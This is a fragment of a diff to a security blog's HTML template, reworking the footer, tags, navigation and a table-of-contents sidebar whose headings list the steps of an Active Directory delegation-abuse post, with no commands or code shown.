-  <img class="cover-img" src="/img/thumbnails/aktivkatalog-2-hack-lu-ctf-2025-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">AKTIVKATALOG 2 - Hack.lu CTF 2025</span>
-                  <time datetime="2025-10-20T16:30:27.000Z">Oct 20, 2025</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#RBCD"><span class="toc-text">RBCD</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Enumerate-MachineAccountQuota"><span class="toc-text">Enumerate MachineAccountQuota</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Create-a-new-machine-account"><span class="toc-text">Create a new machine account</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute"><span class="toc-text">Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Write-the-attribute"><span class="toc-text">Write the attribute</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-a-ticket"><span class="toc-text">Obtain a ticket</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Pass-the-ticket"><span class="toc-text">Pass the ticket</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Using-NetExec"><span class="toc-text">Using NetExec</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SPN-less-RBCD"><span class="toc-text">SPN-less RBCD</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Normal-RBCD"><span class="toc-text">Normal RBCD</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-a-TGT-through-overpass-the-hash-to-use-RC4"><span class="toc-text">Obtain a TGT through overpass-the-hash to use RC4</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-the-TGT-session-key"><span class="toc-text">Obtain the TGT session key</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Change-the-controlledaccountwithoutSPN%E2%80%99s-NT-hash-with-the-TGT-session-key"><span class="toc-text">Change the controlledaccountwithoutSPN’s NT hash with the TGT session key</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy"><span class="toc-text">Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Pass-the-ticket-1"><span class="toc-text">Pass the ticket</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Vulnlab-Machines-x2F-Chains"><span class="toc-text">Vulnlab Machines&#x2F;Chains</span></a></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/rbcd/">#rbcd</a></li><li><a href="/tags/delegation/">#delegation</a></li><li><a href="/tags/spn-less-rbcd/">#spn-less rbcd</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Phantom-Vulnlab/" rel="prev"><small>Older</small><span>Phantom - Vulnlab</span></a>
+          <a class="is-next" href="/Windows-Privesc/" rel="next"><small>Newer</small><span>Windows Privilege Escalation</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Phantom-Vulnlab/">Phantom - Vulnlab</a><time datetime="2024-07-14T10:32:45.000Z">Jul 2024</time></li><li><a href="/Abusing-Unconstrained-Delegation/">Abusing Unconstrained Delegation</a><time datetime="2025-01-31T17:58:46.000Z">Jan 2025</time></li><li><a href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/">AKTIVKATALOG 2 - Hack.lu CTF 2025</a><time datetime="2025-10-20T16:30:27.000Z">Oct 2025</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#RBCD"><span class="toc-text">RBCD</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Enumerate-MachineAccountQuota"><span class="toc-text">Enumerate MachineAccountQuota</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Create-a-new-machine-account"><span class="toc-text">Create a new machine account</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute"><span class="toc-text">Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Write-the-attribute"><span class="toc-text">Write the attribute</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-a-ticket"><span class="toc-text">Obtain a ticket</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Pass-the-ticket"><span class="toc-text">Pass the ticket</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Using-NetExec"><span class="toc-text">Using NetExec</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#SPN-less-RBCD"><span class="toc-text">SPN-less RBCD</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Normal-RBCD"><span class="toc-text">Normal RBCD</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-a-TGT-through-overpass-the-hash-to-use-RC4"><span class="toc-text">Obtain a TGT through overpass-the-hash to use RC4</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-the-TGT-session-key"><span class="toc-text">Obtain the TGT session key</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Change-the-controlledaccountwithoutSPN%E2%80%99s-NT-hash-with-the-TGT-session-key"><span class="toc-text">Change the controlledaccountwithoutSPN’s NT hash with the TGT session key</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy"><span class="toc-text">Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Pass-the-ticket-1"><span class="toc-text">Pass the ticket</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Vulnlab-Machines-x2F-Chains"><span class="toc-text">Vulnlab Machines&#x2F;Chains</span></a></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -372,7 +334,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
